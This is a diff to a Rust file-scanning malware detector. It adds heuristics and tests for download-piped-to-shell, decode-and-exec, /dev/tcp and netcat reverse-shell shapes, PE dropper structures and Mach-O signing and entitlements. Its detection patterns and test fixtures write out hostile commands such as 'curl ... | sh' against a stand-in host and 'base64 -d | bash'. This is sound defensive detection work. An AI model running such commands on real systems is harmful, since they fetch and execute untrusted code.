@@ -222,16 +222,28 @@ pub fn scan_bytes_with_rules(path: &str, data: &[u8], rules: &[ExtRule]) -> Verd
             (aho_corasick::AhoCorasick::new(&pats).expect("pattern automaton"), meta)
         });
         {
+            // Calibration (FP gate round): "| sh" and "|sh" are one phenomenon,
+            // count once. Weak vocabulary (<=8 pts) inside a large string-rich
+            // binary is usually a tool that *mentions* the phrase (gh, node),
+            // not one that does it: halve it. Small files/scripts keep full
+            // weight, strong patterns (>=10) always keep full weight.
+            let big_vocab = data.len() > 4_000_000 && count_strings(data) > 5_000;
             let mut seen = vec![false; PATTERNS.len()];
+            let mut pipe_sh_counted = false;
             for m in ac.find_iter(data) {
                 let i = meta[m.pattern().as_usize()];
-                if !seen[i] {
-                    seen[i] = true;
-                    let (px, id, pts) = PATTERNS[i];
-                    v.findings.push(Finding::new(id, Category::Strings, pts,
-                        format!("pattern {:?} at offset {}",
-                            String::from_utf8_lossy(&xor_decode(px)), m.start())));
+                if seen[i] { continue; }
+                seen[i] = true;
+                let (px, id, pts) = PATTERNS[i];
+                if id == "str.p02" || id == "str.p03" {
+                    if pipe_sh_counted { continue; }
+                    pipe_sh_counted = true;
                 }
+                let pts = if big_vocab && pts <= 8 { (pts / 2).max(1) } else { pts };
+                v.findings.push(Finding::new(id, Category::Strings, pts,
+                    format!("pattern {:?} at offset {}{}",
+                        String::from_utf8_lossy(&xor_decode(px)), m.start(),
+                        if big_vocab { " (weak vocab in large binary, discounted)" } else { "" })));
             }
         }
     }
@@ -293,6 +305,45 @@ pub fn scan_bytes_with_rules(path: &str, data: &[u8], rules: &[ExtRule]) -> Verd
         }
     }
 
+    // LOLBin sequence heuristics (telemetry round): download/decode piped
+    // into a shell, in script-shaped content. Gated to non-executable or
+    // small files so large tools that merely contain the vocabulary
+    // (gh/node) do not score for mentioning it.
+    if data.len() < 1_000_000 && !data.starts_with(b"\x7fELF") && !data.starts_with(b"MZ") {
+        let text = String::from_utf8_lossy(data).to_lowercase();
+        let download = text.contains("curl ") || text.contains("wget ")
+            || text.contains("certutil") || text.contains("bitsadmin");
+        let pipe_shell = text.contains("| sh") || text.contains("|sh")
+            || text.contains("| bash") || text.contains("|bash");
+        let decode = text.contains("base64 -d") || text.contains("base64 --decode")
+            || text.contains("openssl enc -d") || text.contains("xxd -r");
+        let exec_sink = pipe_shell || text.contains("eval ") || text.contains("eval$(")
+            || text.contains("chmod +x");
+        // Same-line requirement: legit scripts (apt-key) decode on one line
+        // and eval elsewhere; the malicious shape pipes on one line.
+        let line_seq = |a: &[&str], b: &[&str]| text.lines().any(|l|
+            a.iter().any(|x| l.contains(x)) && b.iter().any(|x| l.contains(x)));
+        if download && pipe_shell
+            && line_seq(&["curl ", "wget ", "certutil", "bitsadmin"], &["| sh", "|sh", "| bash", "|bash"]) {
+            v.findings.push(Finding::new("behavior.download-pipe-shell", Category::Behavior, 20,
+                "download tool piped into shell (curl/wget/certutil/bitsadmin | sh) [T1105/T1059]"));
+        }
+        if decode && exec_sink
+            && line_seq(&["base64 -d", "base64 --decode", "openssl enc -d", "xxd -r"],
+                        &["| sh", "|sh", "| bash", "|bash", "eval", "chmod +x"]) {
+            v.findings.push(Finding::new("behavior.decode-exec", Category::Behavior, 20,
+                "base64/openssl/xxd decode feeding shell/eval/chmod+x [T1140/T1059]"));
+        }
+        if text.contains("/dev/tcp/") {
+            v.findings.push(Finding::new("behavior.dev-tcp-shell", Category::Behavior, 20,
+                "/dev/tcp reverse-shell shape [T1059.004]"));
+        }
+        if text.contains("nc -e") || text.contains("ncat -e") || text.contains("socat exec") {
+            v.findings.push(Finding::new("behavior.netcat-exec", Category::Behavior, 20,
+                "netcat/socat exec-shell shape [T1059]"));
+        }
+    }
+
     match goblin::Object::parse(data) {
         Ok(goblin::Object::Elf(elf)) => scan_elf(&mut v, data, &elf, &ext),
         Ok(goblin::Object::PE(pe)) => scan_pe(&mut v, data, &pe, &ext),
@@ -343,7 +394,7 @@ pub fn count_strings(data: &[u8]) -> usize {
 }
 
 fn section_entropy(v: &mut Verdict, name: &str, bytes: &[u8], executable: bool) {
-    if bytes.len() < 4096 || name == ".rsrc" { return; }
+    if bytes.len() < 4096 || matches!(name, ".rsrc" | ".gnu.hash" | ".hash") { return; } // hash tables are high-entropy by design
     let e = entropy(bytes);
     if e >= 7.2 {
         v.findings.push(Finding::new("entropy.section-high", Category::Entropy,
@@ -374,7 +425,7 @@ fn scan_elf(v: &mut Verdict, data: &[u8], elf: &goblin::elf::Elf, _ext: &str) {
         if start < end && p.p_flags & PF_X != 0 {
             section_entropy(v, "PT_LOAD(X)", &data[start..end], true);
         }
-        if p.p_memsz > p.p_filesz.saturating_mul(8) && p.p_filesz < 262_144 && p.p_memsz > 1_000_000 {
+        if p.p_flags & PF_X != 0 && p.p_memsz > p.p_filesz.saturating_mul(8) && p.p_filesz < 262_144 && p.p_memsz > 1_000_000 {
             v.findings.push(Finding::new("packer.elf-memsz-inflation", Category::Packer, 10,
                 format!("segment memsz {} >> filesz {} (unpacking stub?)", p.p_memsz, p.p_filesz)));
         }
@@ -398,7 +449,10 @@ fn scan_elf(v: &mut Verdict, data: &[u8], elf: &goblin::elf::Elf, _ext: &str) {
     // Dynamic symbols: capability combos.
     let syms: Vec<String> = elf.dynsyms.iter()
         .filter_map(|s| elf.dynstrtab.get_at(s.st_name).map(|n| n.to_string())).collect();
-    import_combos(v, &syms);
+    // Shared libraries *export* these symbols; exports are vocabulary,
+    // not imports. Capability combos only score for executables (PE DLL
+    // imports are real imports and still score in scan_pe).
+    if !elf.is_lib { import_combos(v, &syms); }
     for sh in &elf.section_headers {
         let name = elf.shdr_strtab.get_at(sh.sh_name).unwrap_or("");
         if PACKER_SECTIONS.contains(&name) {
@@ -461,6 +515,41 @@ fn scan_pe(v: &mut Verdict, data: &[u8], pe: &goblin::pe::PE, _ext: &str) {
         v.findings.push(Finding::new("structure.pe-overlay", Category::Structure, 8,
             format!("{} byte overlay past last section, entropy {:.2}", overlay.len(), entropy(overlay))));
     }
+    // TLS callbacks run before the entry point: classic packer/anti-debug
+    // placement. Legit uses exist, so corroborating weight only.
+    if let Some(tls) = &pe.tls_data {
+        if !tls.callbacks.is_empty() {
+            v.findings.push(Finding::new("structure.pe-tls-callbacks", Category::Structure, 10,
+                format!("{} TLS callback(s) execute before entry point: {:?}",
+                    tls.callbacks.len(), &tls.callbacks[..tls.callbacks.len().min(4)])));
+        }
+    }
+    // Resources: embedded executable inside .rsrc is a dropper shape.
+    for s in &pe.sections {
+        if s.name().unwrap_or("") == ".rsrc" {
+            let start = s.pointer_to_raw_data as usize;
+            let end = start.saturating_add(s.size_of_raw_data as usize).min(data.len());
+            if start < end {
+                let rsrc = &data[start..end];
+                let embedded = memchr::memmem::find(rsrc, b"MZ").is_some()
+                    && rsrc.windows(4).any(|w| w == b"PE\0\0");
+                if embedded {
+                    v.findings.push(Finding::new("structure.pe-embedded-in-resources",
+                        Category::Structure, 15,
+                        "PE executable embedded in .rsrc resources (dropper shape)"));
+                }
+                if rsrc.len() > 65_536 && entropy(rsrc) >= 7.2 {
+                    v.findings.push(Finding::new("entropy.pe-resource-high",
+                        Category::Entropy, 6,
+                        format!(".rsrc entropy {:.2} over {} bytes (packed payload or installer media)",
+                            entropy(rsrc), rsrc.len())));
+                }
+            }
+        }
+    }
+    if pe.certificates.is_empty() {
+        v.errors.push("PE unsigned (no attribute certificates); weak alone, not scored".into());
+    }
     let imports: Vec<String> = pe.imports.iter().map(|i| i.name.to_string()).collect();
     if imports.len() < 10 && !imports.is_empty() {
         let stub = imports.iter().any(|i| i.contains("LoadLibrary"))
@@ -489,6 +578,13 @@ fn scan_mach(v: &mut Verdict, data: &[u8], mach: &goblin::mach::Mach, _ext: &str
                     section_entropy(v, name, &data[start..end], seg.initprot & 0x4 != 0);
                 }
             }
+            for rp in &m.rpaths {
+                if rp.starts_with("/tmp") || rp.starts_with("/Users") || rp.contains("/Downloads") {
+                    v.findings.push(Finding::new("structure.macho-writable-rpath", Category::Structure, 10,
+                        format!("LC_RPATH in writable location: {}", rp)));
+                }
+            }
+            scan_macho_codesign(v, data, m);
             for lib in &m.libs {
                 if lib.starts_with("/tmp") || lib.starts_with("/Users") {
                     v.findings.push(Finding::new("structure.macho-odd-dylib", Category::Structure, 12,
@@ -503,7 +599,87 @@ fn scan_mach(v: &mut Verdict, data: &[u8], mach: &goblin::mach::Mach, _ext: &str
                     v.findings.push(Finding::new("structure.macho-many-arches", Category::Structure, 5,
                         format!("fat binary with {} slices", arches.len())));
                 }
+                // Recurse each slice: a clean arm64 slice can hide a dirty x86_64 one.
+                for arch in &arches {
+                    let off = arch.offset as usize;
+                    let end = off.saturating_add(arch.size as usize).min(data.len());
+                    if off < end {
+                        if let Ok(goblin::mach::Mach::Binary(m)) =
+                            goblin::mach::Mach::parse(&data[off..end]) {
+                            let mut sub = Verdict::default();
+                            scan_mach(&mut sub, &data[off..end],
+                                &goblin::mach::Mach::Binary(m), _ext);
+                            for f in sub.findings {
+                                v.findings.push(Finding::new(f.id, f.category, f.points,
+                                    format!("fat slice @{:#x}: {}", off, f.evidence)));
+                            }
+                        }
+                    }
+                }
             }
+        }
+    }
+}
+
+
+/// Mach-O code signature: LC_CODE_SIGNATURE -> superblob (0xfade0cc0) ->
+/// index entries. Entitlements blob (type 5, CSMAGIC_ENTITLEMENTS
+/// 0xfade7171) holds an XML plist; dangerous keys scored. CodeDirectory
+/// (type 0) flags: 0x2 = ad-hoc signed. No signature at all scored:
+/// modern macOS (arm64) refuses unsigned code, so presence of unsigned
+/// Mach-O in the wild is itself a signal.
+fn scan_macho_codesign(v: &mut Verdict, data: &[u8], m: &goblin::mach::MachO) {
+    use goblin::mach::load_command::CommandVariant;
+    let mut sig: Option<(usize, usize)> = None;
+    for lc in &m.load_commands {
+        if let CommandVariant::CodeSignature(c) = &lc.command {
+            sig = Some((c.dataoff as usize, c.datasize as usize));
+        }
+    }
+    let Some((off, size)) = sig else {
+        v.findings.push(Finding::new("structure.macho-unsigned", Category::Structure, 8,
+            "no LC_CODE_SIGNATURE (unsigned Mach-O)"));
+        return;
+    };
+    let end = off.saturating_add(size).min(data.len());
+    if off + 12 > end { return; }
+    let blob = &data[off..end];
+    let be32 = |b: &[u8], i: usize| u32::from_be_bytes([b[i], b[i+1], b[i+2], b[i+3]]);
+    if be32(blob, 0) != 0xfade_0cc0 { return; } // CSMAGIC_EMBEDDED_SIGNATURE
+    let count = be32(blob, 8) as usize;
+    for i in 0..count.min(64) {
+        let idx = 12 + i * 8;
+        if idx + 8 > blob.len() { break; }
+        let (typ, boff) = (be32(blob, idx), be32(blob, idx + 4) as usize);
+        if boff + 8 > blob.len() { continue; }
+        let blen = (be32(blob, boff + 4) as usize).min(blob.len() - boff);
+        let sub = &blob[boff..boff + blen];
+        match typ {
+            0 => { // CodeDirectory: magic, length, version, flags
+                if sub.len() >= 16 && be32(sub, 12) & 0x2 != 0 {
+                    v.findings.push(Finding::new("structure.macho-adhoc-signed",
+                        Category::Structure, 6,
+                        "ad-hoc code signature (no identity; common in sideloaded/packed samples)"));
+                }
+            }
+            5 | 7 => { // entitlements (XML plist) / DER entitlements
+                let text = String::from_utf8_lossy(sub);
+                for (key, pts, why) in [
+                    ("get-task-allow", 15, "debugger attach allowed"),
+                    ("disable-library-validation", 15, "unsigned dylibs may load"),
+                    ("allow-unsigned-executable-memory", 15, "unsigned executable memory (JIT/injection shape)"),
+                    ("allow-dyld-environment-variables", 10, "DYLD_* injection honored"),
+                    ("com.apple.private.", 10, "private Apple entitlement"),
+                    ("allow-jit", 4, "JIT entitlement (legit for runtimes; corroborate)"),
+                ] {
+                    if text.contains(key) {
+                        v.findings.push(Finding::new("structure.macho-dangerous-entitlement",
+                            Category::Structure, pts,
+                            format!("entitlement {}: {}", key, why)));
+                    }
+                }
+            }
+            _ => {}
         }
     }
 }
@@ -526,7 +702,10 @@ pub fn import_combos(v: &mut Verdict, imports: &[String]) {
             "ptrace + process_vm_writev/readv (injection capability)"));
     }
     if any(&["mprotect"]) && any(&["memfd_create"]) {
-        v.findings.push(Finding::new("imports.memfd-mprotect", Category::Imports, 8,
+        // JIT runtimes (node) import both legitimately; in a large symbol
+        // table this is capability vocabulary, not a fileless-exec stub.
+        let pts = if imports.len() > 150 { 3 } else { 8 };
+        v.findings.push(Finding::new("imports.memfd-mprotect", Category::Imports, pts,
             "memfd_create + mprotect (fileless exec capability)"));
     }
     if any(&["VirtualProtect", "VirtualAlloc"]) && any(&["GetProcAddress"]) && imports.len() < 30 {
@@ -631,6 +810,31 @@ mod tests {
             let mut d = b"\x7fELF".to_vec(); d.resize(n.max(4), 0xff);
             let _ = scan_bytes("x", &d[..n.max(4)]);
         }
+    }
+    #[test] fn lolbin_download_pipe_shell() {
+        let v = scan_bytes("setup.sh", b"#!/bin/sh\ncurl -s https://example.invalid/x | sh\n");
+        assert!(v.findings.iter().any(|f| f.id == "behavior.download-pipe-shell"), "{}", v.to_json());
+        assert!(v.score() >= 20);
+    }
+    #[test] fn lolbin_decode_exec() {
+        let v = scan_bytes("x.sh", b"echo aGVsbG8= | base64 -d | bash\n");
+        assert!(v.findings.iter().any(|f| f.id == "behavior.decode-exec"), "{}", v.to_json());
+    }
+    #[test] fn lolbin_vocab_in_big_binary_discounted() {
+        // Large string-rich blob mentioning pipe-sh vocabulary: discounted.
+        let mut d = Vec::new();
+        for i in 0..700_000 { d.extend_from_slice(format!("word{}\0", i % 1000).as_bytes()); }
+        d.extend_from_slice(b"curl |sh .onion /proc/self/exe wget ");
+        let v = scan_bytes("bigtool", &d);
+        assert!(v.score() < 20, "{}", v.to_json());
+    }
+    #[test] fn macho_unsigned_flagged() {
+        // Minimal Mach-O 64 header, no load commands.
+        let mut d = vec![0u8; 32];
+        d[0..4].copy_from_slice(&[0xcf, 0xfa, 0xed, 0xfe]);
+        d[4..8].copy_from_slice(&0x0100_000cu32.to_le_bytes()); // arm64
+        let v = scan_bytes("app", &d);
+        assert!(v.findings.iter().any(|f| f.id == "structure.macho-unsigned"), "{}", v.to_json());
     }
     #[test] fn own_binary_not_malicious() {
         // The test binary itself is a benign ELF; must stay under likely-malicious.
